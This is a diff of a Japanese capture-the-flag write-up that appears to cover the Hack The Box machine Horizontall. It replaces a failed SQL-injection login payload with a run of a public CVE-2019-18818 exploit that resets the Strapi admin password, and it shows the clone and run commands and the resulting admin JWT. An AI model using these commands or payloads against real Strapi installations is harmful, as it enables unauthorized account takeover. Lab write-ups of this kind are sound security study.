@@ -196,12 +196,32 @@ strapiのバージョンを確認すると、
 
 ![[assets/Pasted image 20220123104111.png]]
 
-### ログインを試みる
+### CVE-2019-18818でログインを試みる
 
-まずは、SQLiを試すが、ダメだった。
+adminのパスワードをhoge123に変更してみるとうまくいった。
+
+
 ```text
-username: admin '#
-password: tekitou
+lqq(kali?kali)-[~/htb/horizontall]
+mq$ git clone https://github.com/rasyidfox/CVE-2019-18818.git
+Cloning into 'CVE-2019-18818'...
+remote: Enumerating objects: 21, done.
+remote: Counting objects: 100% (21/21), done.
+remote: Compressing objects: 100% (14/14), done.
+remote: Total 21 (delta 1), reused 0 (delta 0), pack-reused 0
+Receiving objects: 100% (21/21), 4.94 KiB | 50.00 KiB/s, done.
+Resolving deltas: 100% (1/1), done.
+
+lqq(kali?kali)-[~/htb/horizontall]
+mq$ cd CVE-2019-18818
+
+lqq(kali?kali)-[~/htb/horizontall/CVE-2019-18818]
+mq$ python3 exploit.py tekitou@tekitou.com http://api-prod.horizontall.htb hoge123
+[*] Detected version(GET /admin/strapiVersion): 3.0.0-beta.17.4
+[*] Sending password reset request...
+[*] Setting new password...
+[*] Response:
+b'{"jwt":"eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJpZCI6MywiaXNBZG1pbiI6dHJ1ZSwiaWF0IjoxNjQyOTAyOTY0LCJleHAiOjE2NDU0OTQ5NjR9.Q6nKruRLaUMvDRQvdfcsltXrpBDokOuNKlmBqq3K2pg","user":{"id":3,"username":"admin","email":"admin@horizontall.htb","blocked":null}}'
 ```
 
 
